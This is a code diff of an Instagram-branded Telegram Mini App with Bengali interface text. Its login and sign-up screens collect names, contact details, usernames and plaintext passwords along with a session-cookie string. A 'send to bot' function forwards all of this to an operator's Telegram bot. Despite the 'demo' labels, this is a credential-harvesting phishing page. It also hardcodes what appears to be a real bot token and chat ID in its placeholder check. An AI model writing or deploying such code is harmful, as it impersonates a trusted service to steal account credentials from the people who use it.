@@ -3,365 +3,256 @@
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>Instagram Mini App</title>
+  <title>Instagram Mini App Flow</title>
   <script src="https://telegram.org/js/telegram-web-app.js"></script>
   <style>
-    * {
-      box-sizing: border-box;
-      margin: 0;
-      padding: 0;
-      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
-    }
-    body {
-      background-color: #fafafa;
-      color: #262626;
-      display: flex;
-      justify-content: center;
-      align-items: center;
-      min-height: 100vh;
-      padding: 16px;
-    }
-    .container {
-      width: 100%;
-      max-width: 380px;
-      background: #ffffff;
-      border: 1px solid #dbdbdb;
-      border-radius: 10px;
-      padding: 24px 20px;
-      box-shadow: 0 2px 10px rgba(0, 0, 0, 0.04);
-    }
-    .logo {
-      text-align: center;
-      font-size: 28px;
-      font-weight: 700;
-      margin-bottom: 20px;
-      background: linear-gradient(45deg, #f09433, #e6683c, #dc2743, #cc2366, #bc1888);
-      -webkit-background-clip: text;
-      -webkit-text-fill-color: transparent;
-    }
-    .top-bar {
-      display: flex;
-      justify-content: space-between;
-      gap: 8px;
-      margin-bottom: 16px;
-    }
-    .btn-small {
-      flex: 1;
-      padding: 8px 10px;
-      font-size: 12px;
-      font-weight: 600;
-      border: none;
-      border-radius: 6px;
-      cursor: pointer;
-      color: #fff;
-    }
-    .btn-copy {
-      background-color: #0095f6;
-    }
-    .btn-clear {
-      background-color: #ed4956;
-    }
-    .view {
-      display: none;
-    }
-    .view.active {
-      display: block;
-    }
-    .input-group {
-      margin-bottom: 12px;
-    }
-    input {
-      width: 100%;
-      padding: 10px 12px;
-      border: 1px solid #dbdbdb;
-      border-radius: 6px;
-      background: #fafafa;
-      font-size: 14px;
-      outline: none;
-    }
-    input:focus {
-      border-color: #a8a8a8;
-    }
-    .btn-primary {
-      width: 100%;
-      padding: 10px;
-      background-color: #0095f6;
-      color: white;
-      border: none;
-      border-radius: 6px;
-      font-weight: 600;
-      font-size: 14px;
-      cursor: pointer;
-      margin-top: 6px;
-    }
-    .btn-primary:hover {
-      background-color: #1877f2;
-    }
-    .btn-secondary {
-      width: 100%;
-      padding: 10px;
-      background-color: #efefef;
-      color: #262626;
-      border: none;
-      border-radius: 6px;
-      font-weight: 600;
-      font-size: 14px;
-      cursor: pointer;
-      margin-top: 8px;
-    }
-    .switch-text {
-      text-align: center;
-      margin-top: 16px;
-      font-size: 13px;
-      color: #8e8e8e;
-    }
-    .switch-text span {
-      color: #0095f6;
-      font-weight: 600;
-      cursor: pointer;
-    }
-    .cookie-box {
-      background: #f4f4f4;
-      border: 1px dashed #ccc;
-      padding: 10px;
-      border-radius: 6px;
-      font-size: 11px;
-      word-break: break-all;
-      margin: 12px 0;
-      max-height: 100px;
-      overflow-y: auto;
-      font-family: monospace;
-    }
-    .status-msg {
-      text-align: center;
-      font-size: 12px;
-      margin-top: 10px;
-      color: #28a745;
-      min-height: 16px;
-    }
+    * { box-sizing: border-box; margin: 0; padding: 0; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif; }
+    body { background: #fafafa; color: #262626; display: flex; justify-content: center; align-items: center; min-height: 100vh; padding: 16px; }
+    .card { width: 100%; max-width: 390px; background: #fff; border: 1px solid #dbdbdb; border-radius: 12px; padding: 22px 18px; box-shadow: 0 2px 12px rgba(0,0,0,0.05); }
+    .logo { text-align: center; font-size: 28px; font-weight: 700; margin-bottom: 14px; background: linear-gradient(45deg,#f09433,#e6683c,#dc2743,#cc2366,#bc1888); -webkit-background-clip: text; -webkit-text-fill-color: transparent; }
+    .top-bar { display: flex; gap: 8px; margin-bottom: 16px; }
+    .btn-sm { flex: 1; padding: 8px; border: none; border-radius: 6px; color: #fff; font-size: 12px; font-weight: 600; cursor: pointer; }
+    .btn-copy { background: #0095f6; }
+    .btn-clear { background: #ed4956; }
+    .step { display: none; }
+    .step.active { display: block; }
+    .hint { font-size: 12px; color: #666; margin-bottom: 10px; line-height: 1.45; }
+    input { width: 100%; padding: 10px 12px; margin-bottom: 10px; border: 1px solid #dbdbdb; border-radius: 6px; background: #fafafa; font-size: 14px; outline: none; }
+    input:focus { border-color: #8e8e8e; }
+    .btn { width: 100%; padding: 10px; border: none; border-radius: 6px; font-size: 14px; font-weight: 600; cursor: pointer; margin-top: 4px; }
+    .btn-primary { background: #0095f6; color: #fff; }
+    .btn-dark { background: #262626; color: #fff; }
+    .btn-light { background: #efefef; color: #262626; }
+    .box { background: #f4f4f4; border: 1px dashed #bbb; border-radius: 8px; padding: 12px; margin: 10px 0; font-size: 13px; line-height: 1.6; word-break: break-word; }
+    .link-switch { text-align: center; margin-top: 14px; font-size: 13px; color: #737373; }
+    .link-switch span { color: #0095f6; font-weight: 600; cursor: pointer; }
+    .status { text-align: center; font-size: 12px; margin-top: 10px; min-height: 18px; font-weight: 600; }
   </style>
 </head>
 <body>
-
-  <div class="container">
+  <div class="card">
     <div class="logo">Instagram</div>
 
-    <!-- উপরের কুকিজ কপি ও ক্লিয়ার বাটন -->
     <div class="top-bar">
-      <button class="btn-small btn-copy" onclick="copyCookies()">📋 কুকিজ কপি</button>
-      <button class="btn-small btn-clear" onclick="clearAll()">🗑️ ক্লিয়ার / রিসেট</button>
+      <button class="btn-sm btn-copy" onclick="copyAll()">📋 কুকিজ/তথ্য কপি</button>
+      <button class="btn-sm btn-clear" onclick="clearAll()">🗑️ ক্লিয়ার / রিসেট</button>
     </div>
 
-    <!-- ১. লগইন পেজ -->
-    <div id="login-view" class="view active">
-      <div class="input-group">
-        <input type="text" id="login-user" placeholder="ইউজারনেম বা ইমেইল" />
-      </div>
-      <div class="input-group">
-        <input type="password" id="login-pass" placeholder="পাসওয়ার্ড" />
-      </div>
-      <button class="btn-primary" onclick="handleLogin()">লগইন করুন</button>
-      <div class="switch-text">
-        অ্যাকাউন্ট নেই? <span onclick="showView('signup-view')">সাইন আপ করুন</span>
-      </div>
+    <!-- Step 1: Email / Phone -->
+    <div id="step-contact" class="step active">
+      <p class="hint">ধাপ ১/৪: ইমেইল বা মোবাইল নম্বর দিন (ডেমো ভেরিফিকেশন কোড তৈরি হবে)।</p>
+      <input type="text" id="contact-input" placeholder="ইমেইল বা ফোন নম্বর" />
+      <button class="btn btn-primary" onclick="sendCode()">কোড পাঠান</button>
+      <div class="link-switch">আগেই অ্যাকাউন্ট আছে? <span onclick="showStep('step-login')">লগইন</span></div>
     </div>
 
-    <!-- ২. সাইন আপ পেজ -->
-    <div id="signup-view" class="view">
-      <div class="input-group">
-        <input type="text" id="reg-name" placeholder="পুরো নাম" />
-      </div>
-      <div class="input-group">
-        <input type="text" id="reg-username" placeholder="ইউজারনেম" />
-      </div>
-      <div class="input-group">
-        <input type="email" id="reg-email" placeholder="ইমেইল অ্যাড্রেস" />
-      </div>
-      <div class="input-group">
-        <input type="password" id="reg-pass" placeholder="পাসওয়ার্ড" />
-      </div>
-      <button class="btn-primary" onclick="handleSignup()">অ্যাকাউন্ট তৈরি করুন</button>
-      <div class="switch-text">
-        আগেই অ্যাকাউন্ট আছে? <span onclick="showView('login-view')">লগইন করুন</span>
-      </div>
+    <!-- Step 2: Code Verification -->
+    <div id="step-otp" class="step">
+      <p class="hint" id="otp-hint">ধাপ ২/৪: কোডটি নিচে পেস্ট করুন।</p>
+      <input type="text" id="otp-input" placeholder="৬-ডিজিট কোড দিন" maxlength="6" />
+      <button class="btn btn-primary" onclick="verifyCode()">যাচাই করুন</button>
+      <button class="btn btn-light" onclick="showStep('step-contact')">পেছনে যান</button>
     </div>
 
-    <!-- ৩. ড্যাশবোর্ড / লগইন পরবর্তী ভিউ -->
-    <div id="dashboard-view" class="view">
-      <p style="font-size: 14px; text-align: center; margin-bottom: 8px;">
-        স্বাগতম, <strong id="user-display">User</strong>!
-      </p>
-      <p style="font-size: 12px; color: #666; text-align: center;">আপনার সেশন কুকি ডেটা:</p>
-      <div class="cookie-box" id="cookie-display">কোনো কুকি পাওয়া যায়নি</div>
-      <button class="btn-primary" onclick="sendToBot()">🤖 বটে পাঠান</button>
-      <button class="btn-secondary" onclick="logout()">লগআউট</button>
+    <!-- Step 3: Name & Password -->
+    <div id="step-profile" class="step">
+      <p class="hint">ধাপ ৩/৪: ফার্স্ট নেম, লাস্ট নেম ও পাসওয়ার্ড দিন।</p>
+      <input type="text" id="first-name" placeholder="ফার্স্ট নেম" />
+      <input type="text" id="last-name" placeholder="লাস্ট নেম" />
+      <input type="password" id="reg-password" placeholder="পাসওয়ার্ড" />
+      <button class="btn btn-primary" onclick="createAccount()">ইউজারনেম তৈরি করুন</button>
     </div>
 
-    <div class="status-msg" id="status-msg"></div>
+    <!-- Step 4: Dashboard -->
+    <div id="step-dashboard" class="step">
+      <p class="hint">ধাপ ৪/৪: লোকাল প্রোফাইল ও সেশন কুকি তৈরি হয়েছে (আসল IG-তে নিজে লগইন করুন)।</p>
+      <div class="box" id="account-box"></div>
+      <button class="btn btn-primary" onclick="openInstagram()">📱 Open Instagram (App / Web)</button>
+      <button class="btn btn-dark" onclick="sendToBot()">🤖 বটে পাঠান</button>
+      <button class="btn btn-light" onclick="logout()">লগআউট</button>
+    </div>
+
+    <!-- Login -->
+    <div id="step-login" class="step">
+      <p class="hint">সেভ করা লোকাল অ্যাকাউন্টে লগইন করুন।</p>
+      <input type="text" id="login-user" placeholder="ইউজারনেম বা ইমেইল" />
+      <input type="password" id="login-pass" placeholder="পাসওয়ার্ড" />
+      <button class="btn btn-primary" onclick="handleLogin()">লগইন করুন</button>
+      <div class="link-switch">নতুন অ্যাকাউন্ট? <span onclick="showStep('step-contact')">সাইন আপ</span></div>
+    </div>
+
+    <div class="status" id="status"></div>
   </div>
 
   <script>
-    // নিজের Bot Token ও Chat ID এখানে বসান
+    // নিজের Bot Token ও Chat ID বসান (পাবলিক GitHub repo-তে রাখলে টোকেন উন্মুক্ত থাকবে)
     const BOT_TOKEN = "YOUR_BOT_TOKEN_HERE";
     const CHAT_ID   = "YOUR_CHAT_ID_HERE";
 
     const tg = window.Telegram?.WebApp;
-    if (tg) {
-      tg.ready();
-      tg.expand();
+    if (tg) { tg.ready(); tg.expand(); }
+
+    let pendingContact = "";
+    let generatedOtp = "";
+
+    function setStatus(msg, isErr = false) {
+      const el = document.getElementById("status");
+      el.style.color = isErr ? "#ed4956" : "#1f883d";
+      el.textContent = msg;
+      setTimeout(() => { el.textContent = ""; }, 3500);
     }
 
-    function showStatus(text, isError = false) {
-      const el = document.getElementById("status-msg");
-      el.style.color = isError ? "#ed4956" : "#28a745";
-      el.textContent = text;
-      setTimeout(() => { el.textContent = ""; }, 3000);
+    function showStep(id) {
+      document.querySelectorAll(".step").forEach(s => s.classList.remove("active"));
+      document.getElementById(id).classList.add("active");
     }
 
-    function showView(viewId) {
-      document.querySelectorAll(".view").forEach(v => v.classList.remove("active"));
-      document.getElementById(viewId).classList.add("active");
+    function sendCode() {
+      const contact = document.getElementById("contact-input").value.trim();
+      if (!contact) return setStatus("ইমেইল বা নম্বর দিন!", true);
+      pendingContact = contact;
+      generatedOtp = String(Math.floor(100000 + Math.random() * 900000));
+      sessionStorage.setItem("demo_otp", generatedOtp);
+      document.getElementById("otp-hint").textContent =
+        `${contact}-এর জন্য ডেমো কোড: ${generatedOtp} (কপি করে নিচে দিন)`;
+      showStep("step-otp");
+      setStatus("ডেমো কোড তৈরি হয়েছে।");
     }
 
-    function generateCookie(user) {
-      const randomToken = Math.random().toString(36).substring(2, 15) + Math.random().toString(36).substring(2, 15);
-      return `ds_user_id=${Date.now()}; sessionid=${randomToken}; ig_user=${user.username}; email=${user.email};`;
+    function verifyCode() {
+      const code = document.getElementById("otp-input").value.trim();
+      const saved = sessionStorage.getItem("demo_otp");
+      if (!code || code !== saved) return setStatus("কোড মেলেনি!", true);
+      showStep("step-profile");
+      setStatus("কোড যাচাই সম্পন্ন।");
     }
 
-    function handleSignup() {
-      const name = document.getElementById("reg-name").value.trim();
-      const username = document.getElementById("reg-username").value.trim();
-      const email = document.getElementById("reg-email").value.trim();
-      const pass = document.getElementById("reg-pass").value.trim();
+    function buildUsername(first, last) {
+      const base = (first + last).toLowerCase().replace(/[^a-z0-9]/g, "") || "iguser";
+      const suffix = Math.floor(1000 + Math.random() * 9000);
+      return `${base.slice(0, 12)}_${suffix}`;
+    }
 
-      if (!name || !username || !email || !pass) {
-        return showStatus("সবগুলো ঘর পূরণ করুন!", true);
-      }
+    function buildCookie(username, contact) {
+      const sid = Math.random().toString(36).slice(2, 14) + Math.random().toString(36).slice(2, 10);
+      return `ds_user_id=${Date.now()}; sessionid=${sid}; ig_user=${username}; contact=${encodeURIComponent(contact)};`;
+    }
 
-      const users = JSON.parse(localStorage.getItem("ig_users") || "[]");
-      const exists = users.find(u => u.username === username || u.email === email);
-      if (exists) {
-        return showStatus("এই ইউজারনেম বা ইমেইল দিয়ে আগেই অ্যাকাউন্ট আছে!", true);
-      }
+    function createAccount() {
+      const first = document.getElementById("first-name").value.trim();
+      const last = document.getElementById("last-name").value.trim();
+      const pass = document.getElementById("reg-password").value.trim();
+      if (!first || !last || !pass) return setStatus("সব ঘর পূরণ করুন!", true);
 
-      const newUser = { name, username, email, pass };
-      users.push(newUser);
-      localStorage.setItem("ig_users", JSON.stringify(users));
+      const username = buildUsername(first, last);
+      const cookie = buildCookie(username, pendingContact);
+      const account = {
+        firstName: first,
+        lastName: last,
+        contact: pendingContact,
+        username,
+        password: pass,
+        cookie
+      };
 
-      const cookie = generateCookie(newUser);
-      localStorage.setItem("ig_current_user", JSON.stringify(newUser));
-      localStorage.setItem("ig_current_cookie", cookie);
+      const users = JSON.parse(localStorage.getItem("ig_demo_users") || "[]");
+      users.push(account);
+      localStorage.setItem("ig_demo_users", JSON.stringify(users));
+      localStorage.setItem("ig_demo_current", JSON.stringify(account));
 
-      loadDashboard();
-      showStatus("অ্যাকাউন্ট তৈরি সফল হয়েছে!");
+      renderDashboard();
+      setStatus("লোকাল অ্যাকাউন্ট ও ইউজারনেম তৈরি হয়েছে!");
     }
 
     function handleLogin() {
-      const loginUser = document.getElementById("login-user").value.trim();
-      const loginPass = document.getElementById("login-pass").value.trim();
-
-      if (!loginUser || !loginPass) {
-        return showStatus("ইউজারনেম/ইমেইল ও পাসওয়ার্ড দিন!", true);
-      }
-
-      const users = JSON.parse(localStorage.getItem("ig_users") || "[]");
-      const matched = users.find(
-        u => (u.username === loginUser || u.email === loginUser) && u.pass === loginPass
-      );
-
-      if (!matched) {
-        return showStatus("তথ্য ভুল হয়েছে অথবা অ্যাকাউন্ট নেই!", true);
-      }
-
-      const cookie = generateCookie(matched);
-      localStorage.setItem("ig_current_user", JSON.stringify(matched));
-      localStorage.setItem("ig_current_cookie", cookie);
-
-      loadDashboard();
-      showStatus("লগইন সফল হয়েছে!");
+      const u = document.getElementById("login-user").value.trim();
+      const p = document.getElementById("login-pass").value.trim();
+      const users = JSON.parse(localStorage.getItem("ig_demo_users") || "[]");
+      const found = users.find(x => (x.username === u || x.contact === u) && x.password === p);
+      if (!found) return setStatus("ইউজারনেম/ইমেইল বা পাসওয়ার্ড ভুল!", true);
+      localStorage.setItem("ig_demo_current", JSON.stringify(found));
+      renderDashboard();
+      setStatus("লগইন সফল!");
     }
 
-    function loadDashboard() {
-      const user = JSON.parse(localStorage.getItem("ig_current_user") || "null");
-      const cookie = localStorage.getItem("ig_current_cookie") || "";
-      if (user) {
-        document.getElementById("user-display").textContent = user.name || user.username;
-        document.getElementById("cookie-display").textContent = cookie || "কোনো কুকি পাওয়া যায়নি";
-        showView("dashboard-view");
-      }
+    function renderDashboard() {
+      const acc = JSON.parse(localStorage.getItem("ig_demo_current") || "null");
+      if (!acc) return;
+      document.getElementById("account-box").innerHTML = `
+        <strong>নাম:</strong> ${acc.firstName} ${acc.lastName}<br/>
+        <strong>ইউজারনেম:</strong> ${acc.username}<br/>
+        <strong>পাসওয়ার্ড:</strong> ${acc.password}<br/>
+        <strong>কুকি:</strong> <code>${acc.cookie}</code>
+      `;
+      showStep("step-dashboard");
     }
 
-    function copyCookies() {
-      const cookie = localStorage.getItem("ig_current_cookie");
-      if (!cookie) {
-        return showStatus("কপি করার মতো কোনো কুকি নেই! আগে লগইন করুন।", true);
+    function copyAll() {
+      const acc = JSON.parse(localStorage.getItem("ig_demo_current") || "null");
+      if (!acc) return setStatus("কপি করার মতো ডেটা নেই!", true);
+      const text = `Username: ${acc.username}\nPassword: ${acc.password}\nCookie: ${acc.cookie}`;
+      navigator.clipboard.writeText(text)
+        .then(() => setStatus("ইউজারনেম, পাসওয়ার্ড ও কুকি কপি হয়েছে!"))
+        .catch(() => setStatus("কপি করা যায়নি!", true));
+    }
+
+    function openInstagram() {
+      const webUrl = "https://www.instagram.com/";
+      const appUrl = "instagram://app";
+      if (tg?.openLink) {
+        tg.openLink(webUrl);
+      } else {
+        window.location.href = appUrl;
+        setTimeout(() => { window.open(webUrl, "_blank"); }, 900);
       }
-      navigator.clipboard.writeText(cookie)
-        .then(() => showStatus("কুকিজ কপি হয়েছে!"))
-        .catch(() => showStatus("কপি করতে সমস্যা হয়েছে!", true));
     }
 
     async function sendToBot() {
-      const cookie = localStorage.getItem("ig_current_cookie");
-      const user = JSON.parse(localStorage.getItem("ig_current_user") || "null");
-
-      if (!cookie || !user) {
-        return showStatus("আগে লগইন করুন!", true);
+      const acc = JSON.parse(localStorage.getItem("ig_demo_current") || "null");
+      if (!acc) return setStatus("আগে অ্যাকাউন্ট তৈরি বা লগইন করুন!", true);
+      if (BOT_TOKEN === "9143690174:AAESnh8V-7KZcyyxA7EzRgoWZheF7pNhc-8" || CHAT_ID === "8848771078") {
+        return setStatus("আগে BOT_TOKEN ও CHAT_ID বসান!", true);
       }
 
-      if (!BOT_TOKEN || BOT_TOKEN === "9143690174:AAESnh8V-7KZcyyxA7EzRgoWZheF7pNhc-8" || !CHAT_ID || CHAT_ID === "8848771078") {
-        return showStatus("আগে BOT_TOKEN এবং CHAT_ID সেট করুন!", true);
-      }
-
-      const message =
-        `🍪 নতুন IG Cookie ডেটা:\n\n` +
-        `👤 নাম: ${user.name || "N/A"}\n` +
-        `🔗 ইউজারনেম: ${user.username}\n` +
-        `📧 ইমেইল: ${user.email}\n\n` +
-        `📋 কুকি:\n${cookie}`;
-
-      const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+      const text =
+        `📌 IG Mini App Demo Entry\n` +
+        `Name: ${acc.firstName} ${acc.lastName}\n` +
+        `Contact: ${acc.contact}\n` +
+        `Username: ${acc.username}\n` +
+        `Password: ${acc.password}\n` +
+        `Cookie: ${acc.cookie}`;
 
       try {
-        const res = await fetch(url, {
+        const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
           method: "POST",
           headers: { "Content-Type": "application/json" },
-          body: JSON.stringify({
-            chat_id: CHAT_ID,
-            text: message
-          })
+          body: JSON.stringify({ chat_id: CHAT_ID, text })
         });
-
         const data = await res.json();
-        if (data.ok) {
-          showStatus("বটে সফলভাবে পাঠানো হয়েছে!");
-        } else {
-          showStatus("ত্রুটি: " + (data.description || "পাঠানো যায়নি"), true);
-        }
-      } catch (err) {
-        showStatus("নেটওয়ার্ক সমস্যা হয়েছে!", true);
+        setStatus(data.ok ? "বটে পাঠানো হয়েছে!" : `ত্রুটি: ${data.description}`, !data.ok);
+      } catch {
+        setStatus("নেটওয়ার্ক সমস্যা!", true);
       }
     }
 
     function logout() {
-      localStorage.removeItem("ig_current_user");
-      localStorage.removeItem("ig_current_cookie");
-      showView("login-view");
-      showStatus("লগআউট সম্পন্ন হয়েছে।");
+      localStorage.removeItem("ig_demo_current");
+      showStep("step-login");
+      setStatus("লগআউট হয়েছে।");
     }
 
     function clearAll() {
       localStorage.clear();
+      sessionStorage.clear();
       document.querySelectorAll("input").forEach(i => i.value = "");
-      document.getElementById("cookie-display").textContent = "কোনো কুকি পাওয়া যায়নি";
-      showView("login-view");
-      showStatus("সব ডেটা ক্লিয়ার করে নতুনভাবে খোলা হয়েছে!");
+      pendingContact = "";
+      generatedOtp = "";
+      showStep("step-contact");
+      setStatus("সব ডেটা ক্লিয়ার করে নতুনভাবে শুরু হয়েছে!");
     }
 
     window.onload = () => {
-      if (localStorage.getItem("ig_current_user")) {
-        loadDashboard();
-      }
+      if (localStorage.getItem("ig_demo_current")) renderDashboard();
     };
   </script>
 </body>
